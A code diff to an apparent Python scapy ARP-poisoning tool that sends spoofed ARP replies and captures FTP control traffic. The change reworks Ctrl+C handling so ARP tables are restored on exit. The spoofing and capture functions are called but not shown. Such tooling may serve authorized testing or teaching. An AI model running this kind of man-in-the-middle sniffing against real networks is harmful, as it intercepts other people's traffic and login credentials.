@@ -4,6 +4,7 @@ from scapy.all import conf, get_if_addr, get_if_hwaddr, sniff, ARP, Ether, Raw, 
 import argparse
 import ipaddress
 import re
+import signal
 
 def parse_arguments():
     parser = argparse.ArgumentParser(
@@ -101,17 +102,26 @@ def main():
     packet_to_src.show()
     packet_to_target.show()
 
+    stop_requested = False
+
+    def request_stop(signum, frame):
+        nonlocal stop_requested
+        stop_requested = True
+
+    previous_handler = signal.signal(signal.SIGINT, request_stop)
     print("Sending ARP replies and capturing FTP control traffic. Press Ctrl+C to restore the ARP tables.")
     try:
-        while True:
+        while not stop_requested:
             send_arp_packet(packet_to_src, interface)
             send_arp_packet(packet_to_target, interface)
             capture_packets(interface)
-    except KeyboardInterrupt:
-        print("\nStopping ARP poisoning.")
     finally:
-        restore_arp(args, interface)
-        print("ARP restoration packets sent.")
+        try:
+            print("\nStopping ARP poisoning.")
+            restore_arp(args, interface)
+            print("ARP restoration packets sent.")
+        finally:
+            signal.signal(signal.SIGINT, previous_handler)
 
 if __name__ == "__main__":
     main()
